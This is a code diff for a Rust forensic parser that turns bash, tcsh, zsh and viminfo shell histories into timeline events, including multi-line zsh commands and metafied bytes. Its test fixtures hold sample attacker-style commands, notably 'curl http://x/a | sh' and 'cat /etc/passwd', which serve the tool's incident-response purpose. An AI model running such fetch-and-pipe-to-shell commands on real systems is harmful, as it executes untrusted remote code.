@@ -56,8 +56,9 @@ pub fn parse_bash_history(file_path: &Path, computer_name: &str) -> Vec<Event> {
         }
 
         // Check if line is an epoch timestamp: #1710766331
-        if trimmed.starts_with('#') && trimmed.len() > 1 && trimmed[1..].chars().all(|c| c.is_ascii_digit()) {
-            if let Ok(epoch) = trimmed[1..].parse::<i64>() {
+        if trimmed.starts_with('#') && trimmed.len() > 1 && trimmed[1..].trim_start_matches('+').chars().all(|c| c.is_ascii_digit()) {
+            // bash writes `#1710766331`, tcsh `#+1710766331`
+            if let Ok(epoch) = trimmed[1..].trim_start_matches('+').parse::<i64>() {
                 current_epoch = Some(epoch);
                 continue;
             }
@@ -255,53 +256,73 @@ pub fn parse_fish_history(file_path: &Path, computer_name: &str) -> Vec<Event> {
     events
 }
 
-/// Parses .zsh_history with format: : <epoch>:<duration>;<command>
+/// Parses .zsh_history. With EXTENDED_HISTORY each command is `: <epoch>:<duration>;<command>`;
+/// without it (the default of zsh) the file is one command per line with no time, and those
+/// rows take the time the file was last written. A command over several lines ends each line
+/// but the last with a backslash.
 pub fn parse_zsh_history(file_path: &Path, computer_name: &str) -> Vec<Event> {
     let mut events = Vec::new();
-    let file = match File::open(file_path) {
-        Ok(f) => f,
-        Err(_) => return events,
+    let Ok(raw) = fs::read(file_path) else { return events };
+    let fallback_timestamp = fs::metadata(file_path).ok().and_then(|m| m.modified().ok()).map(systemtime_to_iso).unwrap_or_else(|| "1970-01-01T00:00:00.000000Z".to_string());
+    let user = infer_user_from_history_path(file_path);
+    // zsh writes bytes above 0x82 "metafied" (0x83, then the byte xor 0x20): undone before
+    // the text is read, or every command with an accent would not be UTF-8
+    let mut plain = Vec::with_capacity(raw.len());
+    let mut bytes = raw.iter();
+    while let Some(&b) = bytes.next() {
+        if b == 0x83 {
+            if let Some(&next) = bytes.next() {
+                plain.push(next ^ 0x20);
+            }
+        } else {
+            plain.push(b);
+        }
+    }
+    let text = String::from_utf8_lossy(&plain);
+
+    let mut push = |time: Option<i64>, command: &str| {
+        let command = command.trim();
+        if command.is_empty() {
+            return;
+        }
+        let timestamp = time.and_then(|e| epoch_to_iso(e, 0)).unwrap_or_else(|| fallback_timestamp.clone());
+        events.push(Event {
+            source_file: String::new(),
+            timestamp,
+            computer: computer_name.to_string(),
+            artifact: "linux:shell:zsh_history".to_string(),
+            event_id: 0,
+            pid: 0,
+            subject_username: user.clone(),
+            target_username: user.clone(),
+            processname: command.split_whitespace().next().unwrap_or(command).to_string(),
+            commandline: Some(command.to_string()),
+            parentprocessname: "zsh".to_string(),
+            meta: None,
+        });
     };
 
-    let user = infer_user_from_history_path(file_path);
-    let reader = BufReader::new(file);
-
-    for line_res in reader.lines() {
-        let line = match line_res {
-            Ok(l) => l,
-            Err(_) => continue,
+    let mut lines = text.lines();
+    while let Some(line) = lines.next() {
+        let trimmed = line.trim_start();
+        // ": 1710766331:0;vi /etc/ssh/sshd_config"
+        let stamped = trimmed.strip_prefix(": ").and_then(|rest| {
+            let (header, command) = rest.split_once(';')?;
+            let epoch = header.split(':').next()?.trim().parse::<i64>().ok()?;
+            Some((epoch, command))
+        });
+        let (time, first) = match stamped {
+            Some((epoch, command)) => (Some(epoch), command),
+            None => (None, line),
         };
-
-        let trimmed = line.trim();
-        if trimmed.starts_with(": ") {
-            // Format: ": 1710766331:0;vi /etc/ssh/sshd_config"
-            if let Some(semicolon_idx) = trimmed.find(';') {
-                let header = &trimmed[2..semicolon_idx];
-                let command = &trimmed[semicolon_idx + 1..];
-
-                let epoch_str = header.split(':').next().unwrap_or("");
-                if let Ok(epoch) = epoch_str.parse::<i64>() {
-                    let iso_ts = epoch_to_iso(epoch, 0).unwrap_or_else(|| "1970-01-01T00:00:00.000000Z".to_string());
-
-                    let proc_name = command.split_whitespace().next().unwrap_or(command).to_string();
-
-                    events.push(Event {
-                        source_file: String::new(),
-                        timestamp: iso_ts,
-                        computer: computer_name.to_string(),
-                        artifact: "linux:shell:zsh_history".to_string(),
-                        event_id: 0,
-                        pid: 0,
-                        subject_username: user.clone(),
-                        target_username: user.clone(),
-                        processname: proc_name,
-                        commandline: Some(command.to_string()),
-                        parentprocessname: "zsh".to_string(),
-                        meta: None,
-                    });
-                }
-            }
+        let mut command = first.to_string();
+        while command.ends_with('\\') {
+            let Some(more) = lines.next() else { break };
+            command.pop();
+            command.push('\n');
+            command.push_str(more);
         }
+        push(time, &command);
     }
 
     events
@@ -334,7 +355,7 @@ pub fn parse_viminfo(file_path: &Path, computer_name: &str) -> Vec<Event> {
 
         let trimmed = line.trim();
         if trimmed.starts_with('#') {
-            if trimmed.contains("Línea de órdenes") || trimmed.contains("CommandLine History") {
+            if trimmed.contains("Línea de órdenes") || trimmed.contains("CommandLine History") || trimmed.contains("Command Line History") {
                 section = "cmd";
             } else if trimmed.contains("Marcas en el archivo") || trimmed.contains("File marks") {
                 section = "marks";
@@ -502,5 +523,38 @@ mod tests {
         assert_eq!(events.len(), 1);
         assert_eq!(events[0].processname, "cat");
         assert_eq!(events[0].commandline, Some("cat /etc/passwd".to_string()));
+    }
+}
+
+#[cfg(test)]
+mod review_tests {
+    use super::*;
+    use std::io::Write;
+
+    fn temp(name: &str, bytes: &[u8]) -> std::path::PathBuf {
+        let p = std::env::temp_dir().join(format!("caarea_hist_{}_{}", std::process::id(), name));
+        File::create(&p).unwrap().write_all(bytes).unwrap();
+        p
+    }
+
+    #[test]
+    fn a_zsh_history_without_times_and_with_long_commands_is_read() {
+        let p = temp("zsh_plain", b"id\ncurl http://x/a | sh\n: 1710766331:0;for i in 1 2; do\\\necho $i; done\n: 1710766400:0;echo \xc3\x83\x81\n");
+        let events = parse_zsh_history(&p, "H");
+        let _ = std::fs::remove_file(&p);
+        let cmds: Vec<&str> = events.iter().map(|e| e.commandline.as_deref().unwrap()).collect();
+        assert_eq!(cmds, vec!["id", "curl http://x/a | sh", "for i in 1 2; do\necho $i; done", "echo \u{e1}"]);
+        assert_eq!(events[2].timestamp, "2024-03-18T12:52:11.000000Z");
+        assert_eq!(events[0].processname, "id");
+    }
+
+    #[test]
+    fn a_tcsh_history_stamp_is_a_time_and_not_a_command() {
+        let p = temp("tcsh", b"#+1710766331\nwhoami\n");
+        let events = parse_bash_history(&p, "H");
+        let _ = std::fs::remove_file(&p);
+        assert_eq!(events.len(), 1, "{events:?}");
+        assert_eq!(events[0].commandline.as_deref(), Some("whoami"));
+        assert_eq!(events[0].timestamp, "2024-03-18T12:52:11.000000Z");
     }
 }
